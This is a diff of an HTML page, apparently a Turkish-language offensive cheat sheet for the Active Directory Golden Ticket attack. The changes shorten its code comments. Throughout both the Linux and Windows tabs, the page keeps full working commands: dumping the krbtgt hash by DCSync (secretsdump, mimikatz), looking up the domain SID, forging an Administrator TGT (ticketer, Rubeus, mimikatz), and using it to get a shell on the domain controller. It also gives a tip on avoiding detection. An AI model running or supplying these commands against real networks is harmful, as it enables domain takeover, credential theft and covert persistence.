@@ -376,13 +376,13 @@
         <div class="tab-panel" role="tabpanel" id="panel-linux" aria-labelledby="tab-linux">
           <div class="cmd">
             <h3><span class="n">1</span>krbtgt key'ini al</h3>
-            <div class="code" data-lang="bash"><pre><code><span class="cm"># Administrator'ın hash'iyle DCSync yapar, yalnızca krbtgt'nin NT hash'ini ve AES key'lerini çeker</span>
+            <div class="code" data-lang="bash"><pre><code><span class="cm"># krbtgt hash'ini yazar</span>
 impacket-secretsdump -just-dc-user krbtgt -hashes :b4d9c2e17a3f8065d1e9a4c7f02b6e38 corp.local/Administrator@dc01.corp.local</code></pre></div>
           </div>
 
           <div class="cmd">
             <h3><span class="n">2</span>Domain SID'i al</h3>
-            <div class="code" data-lang="bash"><pre><code><span class="cm"># son parametre en yüksek RID; 0 verilince yalnızca domain SID'i yazar</span>
+            <div class="code" data-lang="bash"><pre><code><span class="cm"># domain SID'i yazar</span>
 impacket-lookupsid -hashes :b4d9c2e17a3f8065d1e9a4c7f02b6e38 corp.local/Administrator@10.0.0.10 0
 
 <span class="cm"># NetExec</span>
@@ -391,9 +391,7 @@ nxc ldap 10.0.0.10 -u Administrator -H b4d9c2e17a3f8065d1e9a4c7f02b6e38 --get-si
 
           <div class="cmd">
             <h3><span class="n">3</span>TGT'yi üret</h3>
-            <div class="code" data-lang="bash"><pre><code><span class="cm"># KDC'ye sormadan, krbtgt hash'iyle Administrator adına sahte TGT üretir</span>
-<span class="cm"># varsayılan gruplar: 512, 513, 518, 519, 520 · geçerlilik: 10 yıl</span>
-<span class="cm"># çıktı: Administrator.ccache</span>
+            <div class="code" data-lang="bash"><pre><code><span class="cm"># Administrator adına sahte TGT üretir</span>
 impacket-ticketer -nthash 7c1e9f04b2a85d3e6f19c0a7d4b3e821 -domain-sid S-1-5-21-1004336348-1177238915-682003330 -domain corp.local Administrator
 
 <span class="cm"># AES256 ile (RC4 ticket'lar daha kolay fark edilir)</span>
@@ -402,7 +400,7 @@ impacket-ticketer -aesKey 9d4f1b7c2e8a60d35f1c9e4b7a2d08f6c3e1b95a7d4f20c8e6b1a9
 
           <div class="cmd">
             <h3><span class="n">4</span>Ticket'ı kullan</h3>
-            <div class="code" data-lang="bash"><pre><code><span class="cm"># psexec bağlanırken sahte TGT ile cifs/dc01 ticket'ını kendisi ister</span>
+            <div class="code" data-lang="bash"><pre><code><span class="cm"># ticket'la DC01'e bağlanır</span>
 export KRB5CCNAME=Administrator.ccache
 impacket-psexec -k -no-pass dc01.corp.local
 
@@ -414,7 +412,7 @@ nxc smb dc01.corp.local --use-kcache</code></pre></div>
         <div class="tab-panel" role="tabpanel" id="panel-windows" aria-labelledby="tab-windows" hidden>
           <div class="cmd">
             <h3><span class="n">1</span>krbtgt key'ini ve domain SID'i al</h3>
-            <div class="code" data-lang="cmd"><pre><code><span class="cm">:: kendini DC gibi tanıtıp krbtgt'nin hash'lerini replikasyonla ister</span>
+            <div class="code" data-lang="cmd"><pre><code><span class="cm">:: krbtgt hash'ini yazar</span>
 mimikatz.exe "lsadump::dcsync /domain:corp.local /user:krbtgt" exit
 
 <span class="cm">:: domain SID</span>
@@ -423,7 +421,7 @@ powershell -c "(Get-ADDomain).DomainSID.Value"</code></pre></div>
 
           <div class="cmd">
             <h3><span class="n">2</span>TGT'yi üret ve yükle</h3>
-            <div class="code" data-lang="cmd"><pre><code><span class="cm">:: krbtgt'nin AES256 key'iyle Administrator adına TGT üretir, /ptt ile oturuma yükler</span>
+            <div class="code" data-lang="cmd"><pre><code><span class="cm">:: sahte TGT üretir ve oturuma yükler</span>
 Rubeus.exe golden /aes256:9d4f1b7c2e8a60d35f1c9e4b7a2d08f6c3e1b95a7d4f20c8e6b1a93d5f7c2e04 /user:Administrator /domain:corp.local /sid:S-1-5-21-1004336348-1177238915-682003330 /ptt
 
 <span class="cm">:: mimikatz</span>
@@ -432,7 +430,7 @@ mimikatz.exe "kerberos::golden /domain:corp.local /sid:S-1-5-21-1004336348-11772
 
           <div class="cmd">
             <h3><span class="n">3</span>Ticket'ı kullan</h3>
-            <div class="code" data-lang="cmd"><pre><code><span class="cm">:: ticket oturumda yüklü olduğu için parola sorulmaz</span>
+            <div class="code" data-lang="cmd"><pre><code><span class="cm">:: ticket'la DC01'e bağlanır</span>
 dir \\dc01.corp.local\C$
 PsExec.exe \\dc01.corp.local cmd</code></pre></div>
           </div>
